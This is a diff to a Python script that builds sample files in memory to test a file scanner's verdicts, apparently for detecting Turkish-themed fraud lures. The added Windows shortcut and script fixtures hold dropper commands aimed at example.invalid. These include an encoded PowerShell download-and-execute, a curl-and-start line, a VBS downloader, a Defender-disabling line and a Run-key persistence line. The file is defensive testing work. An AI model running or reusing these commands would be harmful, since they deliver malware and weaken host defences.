@@ -4,6 +4,8 @@ Builds each sample in memory (a fake e-Devlet app, a cargo app that reads SMS, P
 with links, a web page) and prints the verdict the file scanner gives it. Nothing
 harmful is made: the apps hold no code and the links are never opened. The listed
 link is Google's own test page, which Web Risk reports as phishing on purpose.
+Windows shortcuts and scripts are written here too; their commands only name
+example.invalid, a name that can never exist, and nothing is executed.
 Run it in the worker, which holds the Web Risk key:
     dc exec -T worker python scripts/file_samples.py
 """
@@ -114,7 +116,55 @@ def samples():
         ('Fatura.zip', zipped([('Fatura.pdf.exe', b'MZ' + b'\0' * 64)]), {'suspicious', 'malicious'}),
         ('photos.zip', zipped([('tatil/deniz.jpg', b'\xff\xd8\xff\xe0'), ('tatil/notlar.txt', b'merhaba')]), {'not_found', 'unknown'}),
         ('odeme.html', f'<html><body><a href="{GOOGLE_TEST_PHISHING}">Öde</a></body></html>'.encode(), {'malicious'}),
+    ] + shortcut_and_script_samples()
+
+
+def shortcut_and_script_samples():
+    """Shortcuts and scripts written here: the commands only name example.invalid and are never run."""
+    import base64
+    powershell = r'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+    dropper = 'IEX (New-Object Net.WebClient).DownloadString("http://example.invalid/a.ps1")'
+    encoded = base64.b64encode(dropper.encode('utf-16-le')).decode()
+    risky, clean = {'suspicious', 'high_risk', 'malicious'}, {'not_found', 'unknown'}
+    return [
+        ('Fatura.pdf.lnk', shortcut(powershell, '-nop -w hidden -enc ' + encoded, r'C:\Windows\System32\imageres.dll,2'), risky),
+        ('Kargo.lnk', shortcut(r'C:\Windows\System32\mshta.exe', ' ' * 260 + 'http://example.invalid/k.hta'), risky),
+        ('e-Devlet.lnk', shortcut(r'C:\Windows\System32\cmd.exe', '/c curl -o %TEMP%\\a.exe http://example.invalid/a.exe & start %TEMP%\\a.exe'), risky),
+        ('Firefox.lnk', shortcut(r'C:\Program Files\Mozilla Firefox\firefox.exe'), clean),
+        ('Belgeler.lnk', shortcut(r'C:\Users\Public\Documents'), clean),
+        ('odeme.vbs', script('Set s = CreateObject("WScript.Shell")\r\nSet x = CreateObject("MSXML2.XMLHTTP")\r\n'
+                             'x.Open "GET", "http://example.invalid/p.exe", False\r\ns.Run "p.exe", 0, False\r\n'), risky),
+        ('fatura.js', script('var a=String.fromCharCode(87,83);var b=String.fromCharCode(99,114);var c=String.fromCharCode(105);'
+                             'eval(a+b+c);'), risky),
+        ('kur.bat', script('@echo off\r\npowershell -NoProfile -EncodedCommand ' + encoded + '\r\n'), risky),
+        ('guncelle.ps1', script('Set-MpPreference -DisableRealtimeMonitoring $true\r\n'
+                                'Invoke-WebRequest http://example.invalid/u.exe -OutFile $env:TEMP\\u.exe\r\n', 'utf-16'), risky),
+        ('baslat.cmd', script(r'reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v u /d C:\u.exe /f'), risky),
+        ('backup.bat', script('@echo off\r\nxcopy "%USERPROFILE%\\Documents" D:\\Yedek /E /Y\r\necho Tamam\r\n'), clean),
+        ('temizle.ps1', script('Get-ChildItem $env:TEMP -Recurse | Remove-Item -Force -ErrorAction SilentlyContinue\r\nWrite-Host "Bitti"', 'utf-16'), clean),
+        ('menu.js', script('document.querySelector("#menu").addEventListener("click", function () { this.classList.toggle("open"); });'), clean),
+        ('yardim.ps1', script('# Yardım: https://learn.microsoft.com/powershell\r\nGet-Date\r\nGet-Process | Sort-Object CPU | Select-Object -First 5'), clean),
+        ('Rapor.docx', docx('Aylık rapor', 'https://www.tcmb.gov.tr/'), clean),
+        ('notlar.txt', script('Toplantı notları\r\nYarın 10:00 https://www.example.com/takvim\r\n'), clean),
     ]
+
+
+def docx(text, link):
+    """A minimal Word document with one paragraph and one link, without macros."""
+    rels = ('<?xml version="1.0" encoding="UTF-8"?><Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships">'
+            '<Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/officeDocument" Target="word/document.xml"/>'
+            '</Relationships>')
+    doc_rels = ('<?xml version="1.0" encoding="UTF-8"?><Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships">'
+                f'<Relationship Id="rId9" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/hyperlink" Target="{link}" TargetMode="External"/>'
+                '</Relationships>')
+    types = ('<?xml version="1.0" encoding="UTF-8"?><Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types">'
+             '<Default Extension="rels" ContentType="application/vnd.openxmlformats-package.relationships+xml"/>'
+             '<Default Extension="xml" ContentType="application/xml"/>'
+             '<Override PartName="/word/document.xml" ContentType="application/vnd.openxmlformats-officedocument.wordprocessingml.document.main+xml"/></Types>')
+    body = ('<?xml version="1.0" encoding="UTF-8"?><w:document xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main" '
+            'xmlns:r="http://schemas.openxmlformats.org/officeDocument/2006/relationships"><w:body><w:p><w:hyperlink r:id="rId9"><w:r><w:t>'
+            f'{text}</w:t></w:r></w:hyperlink></w:p></w:body></w:document>')
+    return zipped([('[Content_Types].xml', types), ('_rels/.rels', rels), ('word/document.xml', body), ('word/_rels/document.xml.rels', doc_rels)])
 
 
 def main():
